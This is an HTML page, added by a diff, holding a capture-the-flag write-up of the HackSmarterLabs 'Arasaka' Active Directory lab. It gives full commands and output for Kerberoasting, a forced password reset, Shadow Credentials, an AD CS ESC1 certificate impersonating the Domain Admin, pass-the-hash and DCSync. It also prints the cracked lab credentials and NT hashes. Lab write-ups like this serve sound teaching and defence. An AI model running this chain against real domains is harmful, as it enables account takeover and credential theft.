@@ -1,0 +1,405 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Arasaka: assumed-breach to domain admin via Shadow Credentials and ESC1</title>
+  <meta name="description" content="A HackSmarterLabs Active Directory lab: Kerberoast a service account, chain BloodHound ACE paths through two forced takeovers, plant Shadow Credentials, and abuse an AD CS ESC1 misconfiguration to impersonate the Domain Admin via certificate authentication.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">Arasaka</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Medium</span>
+    <span class="ph-badge ph-badge-fill">Active Directory</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>Arasaka: assumed-breach to domain admin via Shadow Credentials and ESC1</h1>
+  <p class="dek">Starting with a low-privilege assumed-breach account, chain three consecutive BloodHound ACE abuses through a Kerberoast crack, a forced LDAP password reset, and Shadow Credentials injection, before exploiting a misconfigured AD CS template to impersonate the Domain Admin entirely through certificate authentication.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: Arasaka (Medium)</span>
+    <span class="pill">Category: Active Directory</span>
+    <span class="pill">Tools: Nmap, NetExec, Impacket, Hashcat, BloodHound, Certipy</span>
+    <span class="pill">OS: Windows Server 2025</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> VPN access to an internal network hosting <code>hacksmarter.local</code>. Starting credentials <code>faraday:hacksmarter123</code> represent a low-privilege assumed-breach scenario. The goal is Domain Admin. No path is provided.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">Foothold</div>
+        <div class="ac-sub">faraday creds</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">Kerberoast</div>
+        <div class="ac-sub">alt.svc / babygirl1</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">GenericAll</div>
+        <div class="ac-sub">reset Yorinobu</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">GenericWrite</div>
+        <div class="ac-sub">Shadow Creds</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">ESC1 Cert</div>
+        <div class="ac-sub">AI_Takeover</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">Domain Admin</div>
+        <div class="ac-sub">the_emperor</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">BloodHound ACE Paths</div>
+        <p>Active Directory uses Access Control Entries (ACEs) to define who can do what to each object. BloodHound collects these and renders them as a graph. <strong>GenericAll</strong> on a user means you control that account completely: you can reset its password without knowing the current one. <strong>GenericWrite</strong> lets you write any non-protected attribute, which includes the <code>msDS-KeyCredentialLink</code> attribute used for certificate-based authentication.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">Shadow Credentials</div>
+        <p>Windows supports authenticating with a certificate instead of a password via PKINIT. The <code>msDS-KeyCredentialLink</code> attribute on a user or computer object stores the public keys trusted for this. If you have GenericWrite on an account, you can write your own public key to that attribute. Then authenticate using the matching private key, obtain a TGT, and extract the account's NT hash without ever knowing its password.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">AD CS ESC1</div>
+        <p>Active Directory Certificate Services issues certificates based on templates. ESC1 is a misconfiguration where a template allows the enrollee to specify an arbitrary Subject Alternative Name (SAN), the template enables client authentication, and low-privileged users have enrollment rights. The result: any enrollee can request a certificate that authenticates as any user in the domain, including Domain Admins, by naming them in the SAN.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">The Investigation</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Map the domain controller</div>
+          <p>A port scan against standard AD ports identifies the full service profile and confirms the target is a domain controller.</p>
+          <pre><code>nmap -sC -sV -p 88,135,389,445,636,3268,3389,5985 10.1.136.214
+
+PORT     STATE SERVICE
+88/tcp   open  kerberos-sec
+135/tcp  open  msrpc
+389/tcp  open  ldap
+445/tcp  open  microsoft-ds
+636/tcp  open  ldapssl
+3268/tcp open  globalcatLDAP
+3269/tcp open  globalcatLDAPssl
+3389/tcp open  ms-wbt-server
+5985/tcp open  wsman</code></pre>
+          <p>All the core AD service ports are open. WinRM on 5985 is worth flagging: it means any account with the right group membership gets a PowerShell shell. The domain name <code>hacksmarter.local</code> is confirmed from the LDAP banner.</p>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>These nine ports are the minimum footprint of a Windows domain controller. Seeing them all open in one scan immediately tells you what you are dealing with and what attack surface to plan against: Kerberos for ticket-based attacks, LDAP for enumeration, SMB for lateral movement, WinRM for remote execution once you have credentials.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Collect BloodHound data and enumerate users</div>
+          <p>With valid credentials, run BloodHound's Python ingestor to collect the full domain graph including users, groups, computers, and ACEs in one pass.</p>
+          <pre><code>mkdir -p /home/max/Documents/HackSmarterLabs/Arasaka/arasaka_bh
+bloodhound-python \
+  -u faraday -p hacksmarter123 \
+  -d hacksmarter.local \
+  -ns 10.1.136.214 \
+  -c All \
+  --zip \
+  -o /home/max/Documents/HackSmarterLabs/Arasaka/arasaka_bh/
+
+<span class="cs">INFO: Found AD domain: hacksmarter.local
+INFO: Connecting to LDAP server: dc01.hacksmarter.local
+INFO: Found 1 domains
+INFO: Found 1 domain controllers
+INFO: Found 2 computers
+INFO: Found 11 users
+INFO: Found 55 groups
+INFO: Enumeration finished</span></code></pre>
+          <p>Load the resulting zip into the BloodHound GUI to see the ACE paths visually. The key relationships that define this lab's entire kill chain come from ACE analysis on service accounts.</p>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>BloodHound queries LDAP with the credentials you supply and reads the security descriptors of every object it finds. Those descriptors contain the ACEs that most AD administrators never look at directly. Rendering them as a graph makes attack paths visible that would take days to find manually by reading raw LDAP output.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Kerberoast alt.svc and crack the RC4 hash</div>
+          <p>Using the faraday account, request service tickets for all accounts with SPNs registered. Any authenticated user can do this.</p>
+          <pre><code>impacket-GetUserSPNs \
+  hacksmarter.local/faraday:hacksmarter123 \
+  -dc-ip 10.1.136.214 \
+  -request \
+  -outputfile /home/max/Documents/HackSmarterLabs/Arasaka/alt_svc.hash
+
+<span class="cs">ServicePrincipalName         Name     MemberOf  PasswordLastSet
+---------------------------  -------  --------  -------------------
+hacksmarter/alt.svc          alt.svc            2025-09-20 19:40:19</span></code></pre>
+          <p>One Kerberoastable account: <code>alt.svc</code>. Check the hash header before choosing a cracking mode. The number after <code>$krb5tgs$</code> identifies the encryption type.</p>
+          <pre><code>head -c 20 /home/max/Documents/HackSmarterLabs/Arasaka/alt_svc.hash
+
+<span class="cb">$krb5tgs$23$</span>*alt.svc</code></pre>
+          <p><code>$23$</code> means RC4 (etype 23). That is hashcat mode 13100, not 19700 (which is AES256). Load the wrong mode and hashcat silently loads zero candidates.</p>
+          <pre><code>hashcat -m 13100 \
+  /home/max/Documents/HackSmarterLabs/Arasaka/alt_svc.hash \
+  /usr/share/wordlists/rockyou.txt
+
+<span class="cs">$krb5tgs$23$*alt.svc$HACKSMARTER.LOCAL$...:babygirl1
+
+Session..........: hashcat
+Status...........: Cracked</span></code></pre>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>A Kerberos service ticket is encrypted with the service account's password hash. Any domain user can request one and take it offline for cracking. RC4 (etype 23) is significantly faster to crack than AES256 (etype 18) because RC4 has no key derivation overhead. When a domain controller still issues RC4 tickets, it means AES encryption was not enforced, leaving the hash crackable at GPU speeds against common wordlists.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Follow the BloodHound path: GenericAll on Yorinobu</div>
+          <p>With <code>alt.svc:babygirl1</code>, the BloodHound graph shows <code>alt.svc</code> holds <strong>GenericAll</strong> on the user <code>Yorinobu</code>. GenericAll is full control, which includes the right to force-reset the account's password without knowing the current one.</p>
+          <p>SMB was intermittently timing out in this environment, so the password reset goes over LDAP instead. The <code>-reset</code> flag uses the ForceChangePassword right rather than a user-driven change, and <code>-protocol ldap</code> routes the request over LDAP port 389.</p>
+          <pre><code>python3 /usr/share/doc/python3-impacket/examples/changepasswd.py \
+  'hacksmarter.local/Yorinobu@10.1.136.214' \
+  -newpass 'Hacked@12345' \
+  -no-pass \
+  -altuser 'alt.svc' \
+  -altpass 'babygirl1' \
+  -reset \
+  -protocol ldap
+
+<span class="cs">[*] Changing the password of hacksmarter.local\Yorinobu
+[*] Connecting to DCE/RPC as hacksmarter.local\alt.svc
+[*] Password was changed successfully for CN=Yorinobu,CN=Users,DC=hacksmarter,DC=local</span></code></pre>
+          <p>Confirm the new credentials work before moving on.</p>
+          <pre><code>netexec smb 10.1.136.214 -u Yorinobu -p 'Hacked@12345'
+
+<span class="cs">SMB   10.1.136.214  445   DC01   [+] hacksmarter.local\Yorinobu:Hacked@12345</span></code></pre>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>GenericAll is the highest-privilege ACE short of being a Domain Admin. ForceChangePassword is one of the extended rights it encompasses: it lets the holder set an account's password to any new value without supplying the current one. The <code>-protocol ldap</code> flag matters here because Impacket's changepasswd defaults to SMB transport, which was failing; LDAP delivers the same LDAP modification under the hood and succeeds when SMB is unreliable.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">GenericWrite on Soulkiller.svc: plant Shadow Credentials</div>
+          <p>The BloodHound graph shows the next link: <code>Yorinobu</code> holds <strong>GenericWrite</strong> on <code>Soulkiller.svc</code>. GenericWrite allows writing any non-protected attribute. The <code>msDS-KeyCredentialLink</code> attribute is not protected, which enables the Shadow Credentials attack.</p>
+          <p>Certipy generates a certificate and key pair, writes the public key to <code>Soulkiller.svc</code>'s <code>msDS-KeyCredentialLink</code>, and saves the private key locally as a PFX.</p>
+          <pre><code>certipy shadow add \
+  -u 'Yorinobu@hacksmarter.local' \
+  -p 'Hacked@12345' \
+  -account 'Soulkiller.svc' \
+  -dc-ip 10.1.136.214
+
+<span class="cs">[*] Targeting user 'Soulkiller.svc'
+[*] Generating certificate
+[*] Certificate generated
+[*] Generating Key Credential
+[*] Key Credential generated with DeviceID '3beebc9b00f4420ca6d42efc28ecca4c'
+[*] Adding Key Credential with device ID '3beebc9b00f4420ca6d42efc28ecca4c' to the Key Credentials for 'Soulkiller.svc'
+[*] Successfully added Key Credential with device ID '3beebc9b00f4420ca6d42efc28ecca4c' to the Key Credentials for 'Soulkiller.svc'
+[*] Saving certificate and private key to 'Soulkiller.svc.pfx'</span></code></pre>
+          <p>Now authenticate using the PFX. The domain controller issues a TGT via PKINIT certificate authentication. Certipy then uses the TGT to retrieve the account's NT hash through the PKCS#12 exchange.</p>
+          <pre><code>certipy auth \
+  -pfx 'Soulkiller.svc.pfx' \
+  -username 'Soulkiller.svc' \
+  -domain 'hacksmarter.local' \
+  -dc-ip 10.1.136.214
+
+<span class="cs">[*] Using principal: 'soulkiller.svc@hacksmarter.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'soulkiller.svc.ccache'
+[*] Trying to retrieve NT hash for 'soulkiller.svc'
+[*] Got hash for 'soulkiller.svc@hacksmarter.local': <span class="cb">aad3b435b51404eeaad3b435b51404ee:f4ab68f27303bcb4024650d8fc5f973a</span></span></code></pre>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>PKINIT is the Kerberos extension that allows a certificate to substitute for a password during authentication. The domain controller trusts any certificate whose public key appears in the target account's <code>msDS-KeyCredentialLink</code> attribute. By writing our own public key there via GenericWrite, we tell the DC to trust our certificate as proof of identity for that account. After authentication, the NT hash is recoverable from the PAC structure in the TGT response, which Certipy extracts automatically via the PKCS#12 exchange (U2U Kerberos).</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">6</div>
+        <div class="step-body">
+          <div class="step-title">Discover the ESC1-vulnerable AD CS template</div>
+          <p>With <code>Soulkiller.svc</code>'s hash in hand, run Certipy's <code>find</code> against the Certificate Authority to identify any misconfigured templates this account has enrollment rights on.</p>
+          <pre><code>certipy find \
+  -u 'Soulkiller.svc@hacksmarter.local' \
+  -hashes ':f4ab68f27303bcb4024650d8fc5f973a' \
+  -dc-ip 10.1.136.214 \
+  -vulnerable \
+  -stdout 2>&1 | grep -A 15 "Template Name"
+
+<span class="cs">Template Name                       : AI_Takeover
+Display Name                        : AI_Takeover
+Certificate Authorities             : hacksmarter-DC01-CA
+Enabled                             : True
+Client Authentication               : True
+Enrollee Supplies Subject           : True
+Requires Manager Approval           : False
+Authorized Signatures Required      : 0
+<span class="cb">Vulnerabilities                     : ESC1 - 'HACKSMARTER.LOCAL\\Soulkiller.svc' can enroll</span></span></code></pre>
+          <p>The <code>AI_Takeover</code> template on CA <code>hacksmarter-DC01-CA</code> is ESC1-vulnerable. Three conditions line up: <strong>Client Authentication</strong> enabled, <strong>Enrollee Supplies Subject</strong> enabled, and <code>Soulkiller.svc</code> has enrollment rights with no manager approval required.</p>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>Certificates issued by an AD CS CA are trusted by the domain for Kerberos authentication. Normally a certificate template specifies what user the cert is for. When "Enrollee Supplies Subject" is on, the person requesting the cert can write any name they want into the Subject Alternative Name field, including users they don't control. Combined with Client Authentication (so the cert can be used to authenticate to AD), this means any account with enrollment rights can get a cert that impersonates any domain user, including Domain Admins.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">7</div>
+        <div class="step-body">
+          <div class="step-title">Request an ESC1 certificate impersonating the Domain Admin</div>
+          <p>The Domain Admin account is <code>the_emperor</code>. First, resolve its SID for the certificate request. The SID is needed on Windows Server 2025 to satisfy the domain controller's enhanced certificate validation.</p>
+          <pre><code># Get the_emperor's SID from BloodHound user data
+python3 -c "
+import json
+with open('arasaka_bh/_20261202205827_users.json') as f:
+    data = json.load(f)
+for user in data.get('data', []):
+    if 'THE_EMPEROR' in user.get('Properties',{}).get('name','').upper():
+        print(user.get('ObjectIdentifier',''))
+"
+<span class="cs">S-1-5-21-3154413470-3340737026-2748725799-1601</span></code></pre>
+          <p>Request the certificate from the ESC1 template, supplying <code>the_emperor</code>'s UPN as the Subject Alternative Name and the SID in the security extension.</p>
+          <pre><code>certipy req \
+  -u 'Soulkiller.svc@hacksmarter.local' \
+  -hashes ':f4ab68f27303bcb4024650d8fc5f973a' \
+  -ca 'hacksmarter-DC01-CA' \
+  -target 10.1.136.214 \
+  -template 'AI_Takeover' \
+  -upn 'the_emperor@hacksmarter.local' \
+  -sid 'S-1-5-21-3154413470-3340737026-2748725799-1601' \
+  -dc-ip 10.1.136.214
+
+<span class="cs">[*] Requesting certificate via RPC
+[*] Request ID is 6
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'the_emperor@hacksmarter.local'
+[*] Certificate object SID is 'S-1-5-21-3154413470-3340737026-2748725799-1601'
+[*] Saving certificate and private key to 'the_emperor.pfx'</span></code></pre>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>The CA issues the certificate because it validates only that the requester has enrollment rights on the template, not that the UPN in the SAN matches the requester's own account. The <code>-sid</code> flag embeds the SID in a certificate security extension introduced in Windows Server 2022. Without it, the domain controller rejects PKINIT authentication with an error about the certificate's identity not mapping to a valid account. With it, the DC can verify the certificate maps to a real account and issue the TGT.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">8</div>
+        <div class="step-body">
+          <div class="step-title">Authenticate as the_emperor and retrieve the root flag</div>
+          <p>Authenticate using the certificate to get <code>the_emperor</code>'s NT hash.</p>
+          <pre><code>certipy auth \
+  -pfx the_emperor.pfx \
+  -username the_emperor \
+  -domain hacksmarter.local \
+  -dc-ip 10.1.136.214
+
+<span class="cs">[*] Certificate identities:
+[*]     SAN UPN: 'the_emperor@hacksmarter.local'
+[*]     Security Extension SID: 'S-1-5-21-3154413470-3340737026-2748725799-1601'
+[*] Using principal: 'the_emperor@hacksmarter.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Trying to retrieve NT hash for 'the_emperor'
+[*] Got hash for 'the_emperor@hacksmarter.local': <span class="cb">aad3b435b51404eeaad3b435b51404ee:d87640b0d83dc7f90f5f30bd6789b133</span></span></code></pre>
+          <p>Pass the hash to SMB's C$ share and pull the root flag from the Administrator's Desktop.</p>
+          <pre><code>smbclient //10.1.136.214/C$ \
+  -U 'hacksmarter.local/the_emperor' \
+  --pw-nt-hash d87640b0d83dc7f90f5f30bd6789b133 \
+  -c 'get "Users\Administrator\Desktop\root.txt"'
+
+<span class="cs">getting file \Users\Administrator\Desktop\root.txt of size 32</span></code></pre>
+          <p>To confirm full Domain Admin access, dump the Administrator account hash via DCSync.</p>
+          <pre><code>python3 /usr/share/doc/python3-impacket/examples/secretsdump.py \
+  -hashes ':d87640b0d83dc7f90f5f30bd6789b133' \
+  'hacksmarter.local/the_emperor@10.1.136.214' \
+  -just-dc-user Administrator
+
+<span class="cs">Administrator:500:aad3b435b51404eeaad3b435b51404ee:<span class="cb">4366ec0f86e29be2a4a5e87a1ba922ec</span>:::</span></code></pre>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>The NT hash recovered from certificate authentication is functionally equivalent to knowing the account's password: Windows accepts it directly in NTLM authentication. The C$ share is the hidden administrative share on the C drive, accessible only to Administrators. DCSync works here because <code>the_emperor</code> is a Domain Admin, and Domain Admins have the Replicating Directory Changes All privilege that allows them to request credential data from NTDS.dit as if they were a replication partner.</p>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <h2 class="heading-deco">Key Takeaways</h2>
+  <hr class="heading-sep">
+  <div class="takeaways">
+
+    <div class="takeaway">
+      <div class="tw-num">1</div>
+      <p><strong>BloodHound ACE chains are the map.</strong> None of the individual ACEs here (GenericAll, GenericWrite, enrollment rights) look alarming in isolation in a typical security review. BloodHound connects them into a single directed path from a low-privilege assumed-breach account to Domain Admin. Run it first on every AD engagement and read the attack paths before anything else.</p>
+    </div>
+
+    <div class="takeaway">
+      <div class="tw-num">2</div>
+      <p><strong>GenericAll means account takeover, no current password needed.</strong> The <code>-reset</code> flag in <code>changepasswd.py</code> exercises the ForceChangePassword extended right, which is included in GenericAll. The target's current password is irrelevant. The <code>-protocol ldap</code> flag is a practical workaround when SMB transport is unreliable on the target network.</p>
+    </div>
+
+    <div class="takeaway">
+      <div class="tw-num">3</div>
+      <p><strong>GenericWrite on a user is enough for a full account takeover via Shadow Credentials.</strong> You do not need the account's password. Writing to <code>msDS-KeyCredentialLink</code> is sufficient to authenticate as the account via PKINIT certificate auth and extract its NT hash. This technique bypasses password-based defenses entirely and leaves minimal logs compared to a password change.</p>
+    </div>
+
+    <div class="takeaway">
+      <div class="tw-num">4</div>
+      <p><strong>ESC1 turns any enrolled account into any domain user.</strong> When "Enrollee Supplies Subject" is on and the template allows Client Authentication, the CA will sign whatever SAN you put in the request. The CA never checks whether you own the identity in the SAN. Any account with enrollment rights becomes a path to Domain Admin if a privileged user exists in the domain.</p>
+    </div>
+
+    <div class="takeaway">
+      <div class="tw-num">5</div>
+      <p><strong>Windows Server 2025 requires the SID extension in certificates for PKINIT.</strong> Without embedding the target's SID using the <code>-sid</code> flag in <code>certipy req</code>, the domain controller rejects the certificate during authentication even though it was issued correctly. This is a WS2025 security enhancement and a common gotcha when reproducing ESC1 walkthroughs written for older environments.</p>
+    </div>
+
+    <div class="takeaway">
+      <div class="tw-num">6</div>
+      <p><strong>Certificate authentication yields the same NT hash as password knowledge.</strong> The NT hash extracted via <code>certipy auth</code> is not a certificate artifact: it is the account's actual NTLM hash, usable for pass-the-hash against SMB, WinRM, or any NTLM-accepting service. This means ESC1 plus certipy auth is a complete credential extraction technique, not just a session token.</p>
+    </div>
+
+  </div>
+
+  <footer>
+    Lab: <a href="https://www.hacksmarter.org" target="_blank" rel="noopener">HackSmarterLabs</a> &middot; Arasaka
+  </footer>
+
+</div>
+</body>
+</html>
